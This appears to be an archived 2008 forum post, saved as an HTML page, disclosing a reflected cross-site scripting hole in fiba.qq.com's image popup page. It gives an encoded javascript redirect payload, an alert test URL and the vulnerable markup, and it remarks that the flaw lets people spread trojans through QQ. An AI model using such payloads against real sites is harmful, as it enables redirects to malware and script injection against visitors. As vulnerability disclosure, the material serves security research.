@@ -1,0 +1,158 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>首发 ~ QQ Fiba 跨站脚本漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>首发 ~ QQ Fiba 跨站脚本漏洞</h1>
+
+<div class="meta">
+
+作者：oldjun
+
+<br>
+
+发布时间：2008-08-20 16:01:53
+
+<br>
+
+浏览：3198
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">首发 ~ QQ Fiba 跨站脚本漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2008-08-20 16:01:53</span>
+<span class="meta_comments"><a href="articles-1280.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-55.html" title="oldjun" rel="author" class="article-meta-data"><i class="fa fa-user"></i>oldjun</a></span>
+                        <span class="meta_eyes">3198</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">漏洞说明：看上去<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Ffiba.qq.com%2F" target="_blank">http://fiba.qq.com/</a>其实是Fiba的站点，腾讯跟FIBA合作后把原来<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.fiba.com%2F" target="_blank">http://www.fiba.com/</a>与域名同等解析，即无论访问哪个站点都是一样的页面，具体的信息可以访问<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Ffiba.qq.com%2F" target="_blank">http://fiba.qq.com/</a>。前段时间我不经意的在<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Ffiba.qq.com%2F" target="_blank">http://fiba.qq.com/</a>里发现了一个很简单的跨站脚本漏洞，其实这不是腾讯的代码，是<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.fiba.com%2F" target="_blank">http://www.fiba.com/</a>做的太差了。至于跨站的漏洞，我不再多说，至少利用此漏洞，大家可以安全的通过QQ传播木马了！<br>
+<br>
+漏洞原因：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Ffiba.qq.com%2Fasp_scripts%2FimgPopup.asp" target="_blank">http://fiba.qq.com/asp_scripts/imgPopup.asp</a>图片显示页面直接获取并显示request到的url值，无任何过滤，导致用户可以提交任意代码，甚至是恶意的木马地址转向。<br>
+<br>
+漏洞利用：<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Ffiba.qq.com%2Fasp_scripts%2FimgPopup.asp%3Furl%3D%256A%2561%2576%2561%2573%2563%2572%2569%2570%2574%253A%256C%256F%2563%2561%2574%2569%256F%256E%252E%2568%2572%2565%2566%253D%2527%2568%2574%2574%2570%253A%252F%252F%2577%2577%2577%252E%256F%256C%2564%256A%2575%256E%252E%2563%256F%256D%2527" target="_blank">http://fiba.qq.com/asp_scripts/imgPopup.asp?url=%6A%61%76%61%73%63%72%69%70%74%3A%6C%6F%63%61%74%69%6F%6E%2E%68%72%65%66%3D%27%68%74%74%70%3A%2F%2F%77%77%77%2E%6F%6C%64%6A%75%6E%2E%63%6F%6D%27</a><br>
+<br>
+前面的提示是安全网址，可以点进去就已经到了<a href="https://www.t00ls.com/" target="_blank">http://www.oldjun.com</a>了，如下图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1705/1705111545cde1e6dd7f01ae22.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1705/1705111545cde1e6dd7f01ae22.jpg" class="size-full visible animated" width="330px"></a></div><br>
+<br>
+测试代码：<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Ffiba.qq.com%2Fasp_scripts%2FimgPopup.asp%3Furl%3Djavascript%3Aalert" target="_blank">http://fiba.qq.com/asp_scripts/imgPopup.asp?url=javascript:alert</a>(/xss/)<br>
+<br>
+源代码：<div id="code0"><pre><code class="javascript">&lt;body style="background:white; margin:0px" onload="initPage()"&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;a href="javascript:window.close()" title="Click to close"&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;img id="img" src="javascript:alert(/xss/)" border="0" /&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;/a&gt;<br>
+&lt;/body&gt;</code></pre></div>提交的url变量直接被用到img标签里，无任何过滤，导致跨站出现！<br>
+<br>
+漏洞状态：已经提交官方，尚未修复~<br>
+<br>
+本文仅限安全研究，请大家不要恶意传播~</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/00/55_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-55.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">oldjun</span></a><span class="posts">132篇文章</span><span class="posts">575篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
